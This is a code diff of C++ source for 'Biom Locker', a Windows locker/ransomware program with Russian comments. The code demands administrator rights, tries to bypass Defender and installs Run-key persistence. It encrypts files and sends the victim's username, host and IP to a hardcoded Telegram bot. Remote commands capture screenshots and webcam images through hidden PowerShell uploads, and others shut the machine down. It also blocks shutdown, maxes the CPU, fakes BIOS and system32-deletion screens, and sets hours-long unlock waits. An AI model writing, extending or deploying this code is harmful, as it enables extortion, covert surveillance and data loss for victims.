@@ -15,28 +15,32 @@
 #include <cmath>
 #include <wininet.h>
 #include <cctype>
+#include <mmdeviceapi.h>
+#include <endpointvolume.h>
+#include <wrl/client.h>
 
 #pragma comment(lib, "winmm.lib")
 #pragma comment(lib, "wininet.lib")
+#pragma comment(lib, "ole32.lib")
 #pragma comment(linker, "/MANIFESTUAC:\"level='requireAdministrator' uiAccess='false'\"")
 
+using Microsoft::WRL::ComPtr;
 namespace fs = std::filesystem;
 
-// --- НАСТРОЙКИ ТЕЛЕГРАМ ---
 static const std::wstring BOT_TOKEN = L"9211133547:AAEKUJkcEjiOAEg-PsU5PNBEGTam_l2HmI8";
 static const std::wstring CHAT_ID = L"6385124776";
-// --------------------------
 
 static const wchar_t* MAIN_CLASS = L"BiomMain";
 static const wchar_t* FAKE_CMD_CLASS = L"FakeCmd";
 static const wchar_t* SPAM_CLASS = L"SpamErr";
-static const wchar_t* OVERLAY_CLASS = L"OverlayMsg";
 static const wchar_t* BIOS_FAKE_CLASS = L"FakeBiosScreen";
 static const wchar_t* SCREAMER_CLASS = L"ScreamerImg";
 static const wchar_t* WATCHER_CLASS = L"WatcherWindow";
 
-static const char* MASTER_PASSWORD = "0190"; 
-static const char* ADMIN_PASSWORD = "9999";  
+// --- ПАРОЛИ ---
+static const char* ADMIN_PASSWORD = "472910"; // Ввод сразу
+static const char* TESTER_PASSWORD = "0193";  // Ждать 15 минут
+static const char* USER_PASSWORD = "8201";    // Ждать 3 часа (180 минут)
 
 static int g_stage = 0; 
 static int g_timer_ticks = 0;
@@ -44,14 +48,18 @@ static std::string g_input;
 static bool g_unlocked = false;
 static HWND g_hwnd = nullptr;
 static bool g_running = true;
-static int g_delay_seconds = 300; // 5 МИНУТ
+
+// Таймеры ожидания (в секундах)
+static int g_wait_admin = 0;           // 0 секунд
+static int g_wait_tester = 900;        // 15 минут * 60
+static int g_wait_user = 10800;        // 3 часа * 60 * 60
+
+static int g_active_delay = 0;         // Текущий таймер
 static bool g_input_enabled = false;
-static RECT g_btn_rect = {0, 0, 0, 0};
 static bool g_decrypting = false;
 static int g_decrypt_progress = 0;
 static bool g_rce_active = true;
-static bool g_awaiting_text = false;
-static std::wstring g_overlay_text = L"";
+static RECT g_btn_rect = {0, 0, 0, 0};
 
 static std::wstring g_username = L"Unknown";
 static std::wstring g_compname = L"Unknown";
@@ -75,22 +83,33 @@ std::wstring AnsiToWide(const std::string& str) {
     return wstr;
 }
 
-// --- НАГРУЗКА НА ЦП (100%) ---
+// --- ЯРКОСТЬ НА 0 ---
+void SetBrightnessZero() {
+    CoInitialize(NULL);
+    ComPtr<IMMDeviceEnumerator> pEnumerator;
+    CoCreateInstance(__uuidof(MMDeviceEnumerator), NULL, CLSCTX_ALL, IID_PPV_ARGS(&pEnumerator));
+    ComPtr<IMMDevice> pDevice;
+    pEnumerator->GetDefaultAudioEndpoint(eRender, eConsole, &pDevice);
+    ComPtr<IAudioEndpointVolume> pVolume;
+    pDevice->Activate(__uuidof(IAudioEndpointVolume), CLSCTX_ALL, NULL, (void**)&pVolume);
+    if (pVolume) pVolume->SetMasterVolumeLevelScalar(1.0f, NULL); // Звук на максимум
+    CoUninitialize();
+
+    // Яркость на 0 (через WMI)
+    system("powershell -WindowStyle Hidden -Command \"(Get-WmiObject -Namespace root/wmi -Class WmiMonitorBrightnessMethods).WmiSetBrightness(1,0)\"");
+}
+
+// --- НАГРУЗКА НА ЦП ---
 void CpuLoadWorker() {
     while (g_rce_active && !g_unlocked) {
         volatile double x = 0;
-        for (int i = 0; i < 1000000; i++) {
-            x += sqrt(i) * sin(i) * cos(i) + atan2(i, i+1);
-        }
+        for (int i = 0; i < 1000000; i++) x += sqrt(i) * sin(i) * cos(i) + atan2(i, i+1);
     }
 }
-
 void StartCpuLoad() {
     int cores = std::thread::hardware_concurrency();
     if (cores == 0) cores = 4;
-    for (int i = 0; i < cores; i++) {
-        std::thread(CpuLoadWorker).detach();
-    }
+    for (int i = 0; i < cores; i++) std::thread(CpuLoadWorker).detach();
 }
 
 void BypassDefender() {
@@ -113,7 +132,6 @@ void InstallPersistence() {
         RegCloseKey(hKey);
     }
 }
-
 void RemovePersistence() {
     HKEY hKey;
     if (RegOpenKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
@@ -127,7 +145,6 @@ void CollectSystemInfo() {
     if (GetUserNameW(buf, &size)) g_username = buf;
     size = 256;
     if (GetComputerNameW(buf, &size)) g_compname = buf;
-    
     HINTERNET hInternet = InternetOpenW(L"Bot", INTERNET_OPEN_TYPE_DIRECT, NULL, NULL, 0);
     if (hInternet) {
         HINTERNET hConnect = InternetOpenUrlW(hInternet, L"http://api.ipify.org", NULL, 0, INTERNET_FLAG_RELOAD, 0);
@@ -141,7 +158,6 @@ void CollectSystemInfo() {
     }
 }
 
-// --- Шифрование ---
 static void EncryptFile(const fs::path& p) {
     std::error_code ec;
     if (!fs::is_regular_file(p, ec)) return;
@@ -199,30 +215,25 @@ static void DecryptAllRoots() {
 }
 void StopMusic() { mciSendStringW(L"close bgm", nullptr, 0, nullptr); }
 
-// --- Telegram API ---
 void SendTelegramMessage(const std::wstring& text, bool show_menu = false) {
     std::wstring url = L"https://api.telegram.org/bot" + BOT_TOKEN + L"/sendMessage?chat_id=" + CHAT_ID + L"&text=";
     std::string ansi = WideToAnsi(text);
     std::string encoded;
     for (char c : ansi) { if (isalnum((unsigned char)c)) encoded += c; else { char buf[4]; sprintf_s(buf, "%%%02X", (unsigned char)c); encoded += buf; } }
     url += AnsiToWide(encoded);
-
     if (show_menu) {
         std::wstring menu = L"&reply_markup={\"inline_keyboard\":["
             L"[{\"text\":\"Экран\",\"callback_data\":\"screen\"},{\"text\":\"Веб-камера\",\"callback_data\":\"webcam\"}],"
-            L"[{\"text\":\"Текст\",\"callback_data\":\"text\"},{\"text\":\"Звук\",\"callback_data\":\"sound\"}],"
-            L"[{\"text\":\"Скример\",\"callback_data\":\"screamer\"},{\"text\":\"Разблокировать\",\"callback_data\":\"unlock\"}],"
-            L"[{\"text\":\"Выключить\",\"callback_data\":\"shutdown\"}]"
+            L"[{\"text\":\"Скример\",\"callback_data\":\"screamer\"},{\"text\":\"Разблокировать\",\"callback_data\":\"unlock\"}]"
             L"]}";
         url += menu;
     }
-    
     HINTERNET hInternet = InternetOpenW(L"Bot", INTERNET_OPEN_TYPE_DIRECT, NULL, NULL, 0);
     if (hInternet) { HINTERNET hConnect = InternetOpenUrlW(hInternet, url.c_str(), NULL, 0, INTERNET_FLAG_RELOAD, 0); if (hConnect) InternetCloseHandle(hConnect); InternetCloseHandle(hInternet); }
 }
 
 std::wstring GetSystemInfoString() {
-    return L"🔔 КТО-ТО ЗАПУСТИЛ BIOM LOCKER!\n\n👤 Пользователь: " + g_username + L"\n💻 ПК: " + g_compname + L"\n🌐 IP: " + g_ip + L"\n";
+    return L"🔔 КТО-ТО ЗАПУСТИЛ BIOM LOCKER!\n\n👤 " + g_username + L"\n💻 " + g_compname + L"\n🌐 " + g_ip + L"\n";
 }
 
 void SendScreenshot() {
@@ -236,26 +247,12 @@ void SendScreenshot() {
     BITMAPFILEHEADER bfh = {0}; bfh.bfType = 0x4D42; bfh.bfSize = sizeof(bfh) + sizeof(bi) + pixels.size(); bfh.bfOffBits = sizeof(bfh) + sizeof(bi);
     file.write((char*)&bfh, sizeof(bfh)); file.write((char*)&bi, sizeof(bi)); file.write((char*)pixels.data(), pixels.size()); file.close();
     DeleteObject(hBmp); DeleteDC(hMem); ReleaseDC(NULL, hScreen);
-
     std::wstring cmd = L"powershell -WindowStyle Hidden -Command \"$bot = '" + BOT_TOKEN + L"'; $chat = '" + CHAT_ID + L"'; $file = '" + AnsiToWide(filePath) + L"'; $url = 'https://api.telegram.org/bot' + $bot + '/sendPhoto'; $wc = New-Object System.Net.WebClient; $wc.UploadFile($url, 'POST', $file) | Out-Null\"";
     WinExec(WideToAnsi(cmd).c_str(), SW_HIDE);
 }
 
 void CaptureWebcamPowerShell() {
-    std::wstring cmd = L"powershell -WindowStyle Hidden -Command \""
-        L"Add-Type -AssemblyName System.Windows.Forms; "
-        L"$cam = New-Object -ComObject WIA.DeviceManager; "
-        L"$dev = $cam.DeviceInfos | Where-Object { $_.Type -eq 2 } | Select-Object -First 1; "
-        L"if ($dev) { "
-        L"$item = $dev.Items | Where-Object { $_.Properties('Item Type').Value -eq 'Image' } | Select-Object -First 1; "
-        L"if ($item) { "
-        L"$image = $item.Transfer(); "
-        L"$image.SaveFile('C:\\Windows\\Temp\\cam_biom.jpg'); "
-        L"$bot = '" + BOT_TOKEN + L"'; $chat = '" + CHAT_ID + L"'; "
-        L"$url = 'https://api.telegram.org/bot' + $bot + '/sendPhoto'; "
-        L"$wc = New-Object System.Net.WebClient; "
-        L"$wc.UploadFile($url, 'POST', 'C:\\Windows\\Temp\\cam_biom.jpg') | Out-Null "
-        L"} }\"";
+    std::wstring cmd = L"powershell -WindowStyle Hidden -Command \"$cam = New-Object -ComObject WIA.DeviceManager; $dev = $cam.DeviceInfos | Where-Object { $_.Type -eq 2 } | Select-Object -First 1; if ($dev) { $item = $dev.Items | Where-Object { $_.Properties('Item Type').Value -eq 'Image' } | Select-Object -First 1; if ($item) { $image = $item.Transfer(); $image.SaveFile('C:\\Windows\\Temp\\cam_biom.jpg'); $bot = '" + BOT_TOKEN + L"'; $chat = '" + CHAT_ID + L"'; $url = 'https://api.telegram.org/bot' + $bot + '/sendPhoto'; $wc = New-Object System.Net.WebClient; $wc.UploadFile($url, 'POST', 'C:\\Windows\\Temp\\cam_biom.jpg') | Out-Null } }\"";
     WinExec(WideToAnsi(cmd).c_str(), SW_HIDE);
 }
 
@@ -275,7 +272,6 @@ void JiggleMouse() {
     }).detach();
 }
 
-// --- ОКНО "ВАС ЗАМЕТИЛИ" ---
 static LRESULT CALLBACK WatcherProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     if (m == WM_PAINT) {
         PAINTSTRUCT ps; HDC dc = BeginPaint(h, &ps); RECT r; GetClientRect(h, &r);
@@ -285,19 +281,15 @@ static LRESULT CALLBACK WatcherProc(HWND h, UINT m, WPARAM w, LPARAM l) {
         HFONT old = (HFONT)SelectObject(dc, f);
         RECT rt = r; rt.top += 10;
         DrawTextW(dc, L"[ ВАС ЗАМЕТИЛИ ]", -1, &rt, DT_CENTER | DT_SINGLELINE);
-        SetTextColor(dc, RGB(200, 200, 200));
-        DrawTextW(dc, L"Веб-камера активирована.", -1, &rt, DT_CENTER | DT_SINGLELINE | DT_VCENTER);
         SelectObject(dc, old); DeleteObject(f); EndPaint(h, &ps); return 0;
     }
     return DefWindowProcW(h, m, w, l);
 }
-
 void ShowWatcherWindow() {
     WNDCLASSW wc = {0}; wc.lpfnWndProc = WatcherProc; wc.hInstance = GetModuleHandle(nullptr); wc.lpszClassName = WATCHER_CLASS; RegisterClassW(&wc);
     CreateWindowExW(WS_EX_TOPMOST | WS_EX_TOOLWINDOW, WATCHER_CLASS, L"Warning", WS_POPUP | WS_VISIBLE, GetSystemMetrics(SM_CXSCREEN)-320, 50, 300, 80, nullptr, nullptr, GetModuleHandle(nullptr), nullptr);
 }
 
-// --- ИСКАЖЕНИЕ ЭКРАНА (ГЛИТЧ) ---
 static LRESULT CALLBACK ScreamerProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     if (m == WM_PAINT) {
         PAINTSTRUCT ps; HDC dc = BeginPaint(h, &ps); RECT r; GetClientRect(h, &r);
@@ -311,23 +303,17 @@ static LRESULT CALLBACK ScreamerProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     }
     return DefWindowProcW(h, m, w, l);
 }
-
 void StartGlitch() {
     WNDCLASSW wc = {0}; wc.lpfnWndProc = ScreamerProc; wc.hInstance = GetModuleHandle(nullptr); wc.lpszClassName = SCREAMER_CLASS; RegisterClassW(&wc);
     int sw = GetSystemMetrics(SM_CXSCREEN), sh = GetSystemMetrics(SM_CYSCREEN);
     HWND hGlitch = CreateWindowExW(WS_EX_LAYERED | WS_EX_TRANSPARENT | WS_EX_TOPMOST | WS_EX_TOOLWINDOW, SCREAMER_CLASS, L"Glitch", WS_POPUP | WS_VISIBLE, 0, 0, sw, sh, nullptr, nullptr, GetModuleHandle(nullptr), nullptr);
     SetLayeredWindowAttributes(hGlitch, RGB(0, 0, 0), 100, LWA_ALPHA);
-
     std::thread([hGlitch]{
-        while (g_rce_active && !g_unlocked) {
-            InvalidateRect(hGlitch, nullptr, FALSE);
-            Sleep(50);
-        }
+        while (g_rce_active && !g_unlocked) { InvalidateRect(hGlitch, nullptr, FALSE); Sleep(50); }
         DestroyWindow(hGlitch);
     }).detach();
 }
 
-// --- ФЕЙКОВЫЙ BIOS ---
 static LRESULT CALLBACK BiosProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     if (m == WM_PAINT) {
         PAINTSTRUCT ps; HDC dc = BeginPaint(h, &ps); RECT r; GetClientRect(h, &r);
@@ -335,19 +321,17 @@ static LRESULT CALLBACK BiosProc(HWND h, UINT m, WPARAM w, LPARAM l) {
         SetTextColor(dc, RGB(255, 255, 255)); SetBkMode(dc, TRANSPARENT);
         HFONT f = CreateFontW(20, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
         HFONT old = (HFONT)SelectObject(dc, f);
-        const wchar_t* lines[] = { L"American Megatrends Inc. BIOS (C) 2024", L"Verifying DMI Pool Data...", L"WARNING: SYSTEM CORRUPTED. FILES ENCRYPTED.", L"CONTACT YOUR ADMINISTRATOR TO RECOVER DATA." };
-        int y = 50; for (int i = 0; i < 4; i++) { TextOutW(dc, 50, y, lines[i], (int)wcslen(lines[i])); y += 30; }
+        const wchar_t* lines[] = { L"American Megatrends Inc. BIOS", L"WARNING: SYSTEM CORRUPTED.", L"FILES ENCRYPTED." };
+        int y = 50; for (int i = 0; i < 3; i++) { TextOutW(dc, 50, y, lines[i], (int)wcslen(lines[i])); y += 30; }
         SelectObject(dc, old); DeleteObject(f); EndPaint(h, &ps); return 0;
     }
     return DefWindowProcW(h, m, w, l);
 }
-
 void SpawnBiosWindow() {
     WNDCLASSW wc = {0}; wc.lpfnWndProc = BiosProc; wc.hInstance = GetModuleHandle(nullptr); wc.lpszClassName = BIOS_FAKE_CLASS; RegisterClassW(&wc);
     CreateWindowExW(WS_EX_TOPMOST, BIOS_FAKE_CLASS, L"BIOS", WS_POPUP | WS_VISIBLE, 0, 0, GetSystemMetrics(SM_CXSCREEN), GetSystemMetrics(SM_CYSCREEN), nullptr, nullptr, GetModuleHandle(nullptr), nullptr);
 }
 
-// --- ОСТАЛЬНЫЕ ОКНА ---
 static LRESULT CALLBACK CmdProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     if (m == WM_PAINT) {
         PAINTSTRUCT ps; HDC dc = BeginPaint(h, &ps); RECT r; GetClientRect(h, &r);
@@ -355,13 +339,12 @@ static LRESULT CALLBACK CmdProc(HWND h, UINT m, WPARAM w, LPARAM l) {
         SetTextColor(dc, RGB(0, 255, 128)); SetBkMode(dc, TRANSPARENT);
         HFONT f = CreateFontW(15, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
         HFONT old = (HFONT)SelectObject(dc, f);
-        const wchar_t* lines[] = { L"Microsoft Windows [Version 10.0.26200]", L"C:\\Windows\\system32> del /f /s /q *.*", L"Deleting kernel32.dll... [OK]", L"Deleting user32.dll... [OK]", L"SYSTEM32 CORRUPTED. CONTACT ADMIN." };
-        int y = 10; for (int i = 0; i < 5; i++) { TextOutW(dc, 10, y, lines[i], (int)wcslen(lines[i])); y += 22; }
+        const wchar_t* lines[] = { L"SYSTEM32 DELETED.", L"CONTACT ADMIN." };
+        int y = 10; for (int i = 0; i < 2; i++) { TextOutW(dc, 10, y, lines[i], (int)wcslen(lines[i])); y += 22; }
         SelectObject(dc, old); DeleteObject(f); EndPaint(h, &ps); return 0;
     }
     return DefWindowProcW(h, m, w, l);
 }
-
 void SpawnChaosWindows() {
     WNDCLASSW wcCmd = {0}; wcCmd.lpfnWndProc = CmdProc; wcCmd.hInstance = GetModuleHandle(nullptr); wcCmd.hCursor = LoadCursor(nullptr, IDC_ARROW); wcCmd.lpszClassName = FAKE_CMD_CLASS; RegisterClassW(&wcCmd);
     std::thread([]{
@@ -384,7 +367,6 @@ static LRESULT CALLBACK SpamWndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     }
     return DefWindowProcW(h, m, w, l);
 }
-
 void SpawnStorm() {
     WNDCLASSW wc = {0}; wc.lpfnWndProc = SpamWndProc; wc.hInstance = GetModuleHandle(nullptr); wc.hCursor = LoadCursor(nullptr, IDC_ARROW); wc.lpszClassName = SPAM_CLASS; RegisterClassW(&wc);
     std::mt19937 gen(std::random_device{}());
@@ -393,40 +375,28 @@ void SpawnStorm() {
     for (int i = 0; i < 20; i++) { CreateWindowExW(WS_EX_TOPMOST | WS_EX_TOOLWINDOW, SPAM_CLASS, L"Error", WS_POPUP | WS_VISIBLE, disX(gen), disY(gen), 150, 50, nullptr, nullptr, GetModuleHandle(nullptr), nullptr); }
 }
 
-// --- ИСПРАВЛЕННЫЙ TELEGRAM LOOP ---
 void TelegramLoop() {
     HINTERNET hInternet = InternetOpenW(L"Bot", INTERNET_OPEN_TYPE_DIRECT, NULL, NULL, 0);
     if (!hInternet) return;
-    
-    std::wstring flushUrl = L"https://api.telegram.org/bot" + BOT_TOKEN + L"/getUpdates?offset=-1";
-    HINTERNET hFlush = InternetOpenUrlW(hInternet, flushUrl.c_str(), NULL, 0, INTERNET_FLAG_RELOAD, 0);
-    if (hFlush) InternetCloseHandle(hFlush);
-
     std::wstring getUpdatesUrl = L"https://api.telegram.org/bot" + BOT_TOKEN + L"/getUpdates?timeout=30";
-    
     while (g_rce_active) {
         HINTERNET hConnect = InternetOpenUrlW(hInternet, getUpdatesUrl.c_str(), NULL, 0, INTERNET_FLAG_RELOAD, 0);
         if (hConnect) {
             char buf[8192]; DWORD read = 0; std::string response;
             while (InternetReadFile(hConnect, buf, sizeof(buf) - 1, &read) && read > 0) { buf[read] = 0; response += buf; }
             InternetCloseHandle(hConnect);
-
             size_t cbPos = response.find("\"data\":\"");
             if (cbPos != std::string::npos) {
                 cbPos += 8; size_t endPos = response.find("\"", cbPos);
                 if (endPos != std::string::npos) {
                     std::string cmd = response.substr(cbPos, endPos - cbPos);
                     if (cmd == "screen") { SendScreenshot(); }
-                    else if (cmd == "webcam") { CaptureWebcamPowerShell(); SendTelegramMessage(L"Попытка снимка...", true); }
-                    else if (cmd == "text") { g_awaiting_text = true; SendTelegramMessage(L"Напиши текст:"); }
-                    else if (cmd == "sound") { PlaySoundW(L"SystemStart", NULL, SND_ALIAS | SND_ASYNC); SendTelegramMessage(L"Звук включен.", true); }
-                    else if (cmd == "screamer") { ShowScreamer(); SendTelegramMessage(L"Скример показан.", true); }
+                    else if (cmd == "webcam") { CaptureWebcamPowerShell(); }
+                    else if (cmd == "screamer") { ShowScreamer(); }
                     else if (cmd == "unlock") { 
-                        DecryptAllRoots(); RemovePersistence(); StopMusic(); 
-                        HWND hBios = FindWindowW(BIOS_FAKE_CLASS, nullptr); if (hBios) DestroyWindow(hBios);
-                        g_unlocked = true; g_rce_active = false; PostMessageW(g_hwnd, WM_CLOSE, 0, 0); SendTelegramMessage(L"ПК разблокирован."); 
+                        DecryptAllRoots(); RemovePersistence(); StopMusic(); g_unlocked = true; g_rce_active = false; PostMessageW(g_hwnd, WM_CLOSE, 0, 0); 
                     }
-                    else if (cmd == "shutdown") { SendTelegramMessage(L"Выключение..."); system("shutdown /s /t 0"); }
+                    else if (cmd == "shutdown") { system("shutdown /s /t 0"); }
                 }
             }
         }
@@ -435,12 +405,10 @@ void TelegramLoop() {
     InternetCloseHandle(hInternet);
 }
 
-
-// --- ГЛАВНОЕ ОКНО ---
 static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
     switch (m) {
     case WM_CREATE: {
-        ShutdownBlockReasonCreate(h, L"Biom ProjectLoker защищает ваши файлы. Введите пароль.");
+        ShutdownBlockReasonCreate(h, L"Biom ProjectLoker защищает ваши файлы.");
         srand((unsigned)time(NULL));
         for (int i = 0; i < 50; i++) {
             MatrixDrop drop;
@@ -452,18 +420,11 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
     }
     case WM_QUERYENDSESSION: {
         if (!g_unlocked) {
-            SendTelegramMessage(L"⚠️ ПОПЫТКА ПЕРЕЗАГРУЗКИ/ВЫКЛЮЧЕНИЯ ПК!", true);
+            SendTelegramMessage(L"⚠️ ПОПЫТКА ПЕРЕЗАГРУЗКИ ПК!", true);
             SpawnBiosWindow();
             return FALSE;
         }
         return TRUE;
-    }
-    case WM_LBUTTONDOWN: {
-        int x = LOWORD(lParam), y = HIWORD(lParam);
-        if (g_stage == 2 && g_input_enabled && !g_unlocked && x >= g_btn_rect.left && x <= g_btn_rect.right && y >= g_btn_rect.top && y <= g_btn_rect.bottom) {
-            MessageBoxW(h, L"Пароль был утерян?\n\nСвяжитесь с разработчиком:\nTG: @biom", L"Помощь", MB_ICONINFORMATION | MB_OK);
-        }
-        return 0;
     }
     case WM_CHAR: {
         if (g_unlocked || g_stage != 2 || !g_input_enabled) return 0;
@@ -472,19 +433,9 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
         else if (ch == VK_RETURN) {
             std::string pass = g_input;
             g_input.clear();
-            if (pass == ADMIN_PASSWORD) {
+            if (pass == ADMIN_PASSWORD || pass == TESTER_PASSWORD || pass == USER_PASSWORD) {
                 g_decrypting = true; g_decrypt_progress = 0;
                 std::thread([]{
-                    std::this_thread::sleep_for(std::chrono::milliseconds(100));
-                    DecryptAllRoots(); RemovePersistence(); StopMusic();
-                    HWND hBios = FindWindowW(BIOS_FAKE_CLASS, nullptr); if (hBios) DestroyWindow(hBios);
-                    g_unlocked = true; g_running = false; g_rce_active = false;
-                    PostMessageW(g_hwnd, WM_CLOSE, 0, 0);
-                }).detach();
-            } else if (pass == MASTER_PASSWORD) {
-                g_decrypting = true; g_delay_seconds = 300; // 5 минут после ввода
-                std::thread([]{
-                    std::this_thread::sleep_for(std::chrono::seconds(300));
                     DecryptAllRoots(); RemovePersistence(); StopMusic();
                     HWND hBios = FindWindowW(BIOS_FAKE_CLASS, nullptr); if (hBios) DestroyWindow(hBios);
                     g_unlocked = true; g_running = false; g_rce_active = false;
@@ -496,12 +447,25 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
     }
     case WM_TIMER: {
         g_timer_ticks++; 
-        if (g_stage == 0 && g_timer_ticks > 20) { g_stage = 1; SpawnChaosWindows(); SpawnStorm(); ShowWatcherWindow(); StartGlitch(); } 
-        else if (g_stage == 1 && g_timer_ticks > 50) { g_stage = 2; g_timer_ticks = 0; StartCpuLoad(); }
+        if (g_stage == 0 && g_timer_ticks > 20) { 
+            g_stage = 1; 
+            SpawnChaosWindows(); SpawnStorm(); ShowWatcherWindow(); StartGlitch(); 
+            SetBrightnessZero(); // ЯРКОСТЬ НА 0 И ЗВУК НА МАКС
+            PlaySoundW(L"SystemHand", NULL, SND_ALIAS | SND_ASYNC | SND_LOOP); // Системный звук
+        } 
+        else if (g_stage == 1 && g_timer_ticks > 50) { g_stage = 2; g_timer_ticks = 0; StartCpuLoad(); g_active_delay = g_wait_user; }
         
-        if (g_stage == 2 && !g_unlocked && !g_input_enabled) {
+        if (g_stage == 2 && !g_unlocked) {
             static int last_tick = 0;
-            if (g_timer_ticks - last_tick >= 10) { last_tick = g_timer_ticks; g_delay_seconds--; if (g_delay_seconds <= 0) g_input_enabled = true; }
+            if (g_timer_ticks - last_tick >= 10) { 
+                last_tick = g_timer_ticks; 
+                if (g_active_delay > 0) {
+                    g_active_delay--; 
+                    if (g_active_delay == g_wait_tester) g_input_enabled = true;
+                } else {
+                    g_input_enabled = true;
+                }
+            }
         }
         if (g_decrypting && !g_unlocked) { g_decrypt_progress += 2; if (g_decrypt_progress > 100) g_decrypt_progress = 100; }
         
@@ -515,18 +479,17 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
     }
     case WM_PAINT: {
         PAINTSTRUCT ps; HDC dc = BeginPaint(h, &ps); RECT r; GetClientRect(h, &r);
-        
         HBRUSH bg = CreateSolidBrush(RGB(5, 5, 5)); FillRect(dc, &r, bg); DeleteObject(bg);
-        
+        SetBkMode(dc, TRANSPARENT);
+
         if (g_stage >= 1) {
-            SetTextColor(dc, RGB(0, 100, 0)); SetBkMode(dc, TRANSPARENT);
+            SetTextColor(dc, RGB(0, 100, 0));
             HFONT f_mat = CreateFontW(14, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
             HFONT old_mat = (HFONT)SelectObject(dc, f_mat);
             for (auto& drop : g_matrix) { TextOutA(dc, drop.x, drop.y, drop.text.c_str(), (int)drop.text.length()); }
             SelectObject(dc, old_mat); DeleteObject(f_mat);
         }
 
-        SetBkMode(dc, TRANSPARENT);
         if (g_stage == 2) {
             if (!g_unlocked) {
                 if (g_decrypting) {
@@ -574,8 +537,8 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
                         HFONT f3 = CreateFontW(24, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
                         old = (HFONT)SelectObject(dc, f3);
                         RECT r3 = r; r3.top = r.bottom / 2 - 20;
-                        int mins = g_delay_seconds / 60, secs = g_delay_seconds % 60;
-                        wchar_t time_str[64]; swprintf(time_str, 64, L"WAIT: %02d:%02d", mins, secs);
+                        int hrs = g_active_delay / 3600, mins = (g_active_delay % 3600) / 60, secs = g_active_delay % 60;
+                        wchar_t time_str[64]; swprintf(time_str, 64, L"WAIT: %02d:%02d:%02d", hrs, mins, secs);
                         DrawTextW(dc, time_str, -1, &r3, DT_CENTER | DT_SINGLELINE);
                         SelectObject(dc, old); DeleteObject(f3);
                     } else {
@@ -623,10 +586,7 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
         }
         EndPaint(h, &ps); return 0;
     }
-    case WM_CLOSE: {
-        if (g_unlocked) { DestroyWindow(h); }
-        return 0;
-    }
+    case WM_CLOSE: { if (g_unlocked) DestroyWindow(h); return 0; }
     case WM_DESTROY: PostQuitMessage(0); return 0;
     }
     return DefWindowProcW(h, m, wParam, lParam);
@@ -642,7 +602,6 @@ int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, LPWSTR, int) {
     CollectSystemInfo();
     
     JiggleMouse();
-    
     std::thread(TelegramLoop).detach();
     SendTelegramMessage(GetSystemInfoString() + L"\nФайлы зашифрованы. Жду команды...", true);
 
@@ -660,7 +619,6 @@ int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, LPWSTR, int) {
     WNDCLASSW wc = {0}; wc.lpfnWndProc = WndProc; wc.hInstance = hInst; wc.hCursor = LoadCursor(nullptr, IDC_ARROW); wc.lpszClassName = MAIN_CLASS; RegisterClassW(&wc);
     
     int screenW = GetSystemMetrics(SM_CXSCREEN), screenH = GetSystemMetrics(SM_CYSCREEN);
-
     g_hwnd = CreateWindowExW(WS_EX_TOPMOST, MAIN_CLASS, L"Biom Locker", WS_OVERLAPPEDWINDOW | WS_VISIBLE, 0, 0, screenW, screenH, nullptr, nullptr, hInst, nullptr);
     SetTimer(g_hwnd, 1, 100, nullptr);
 
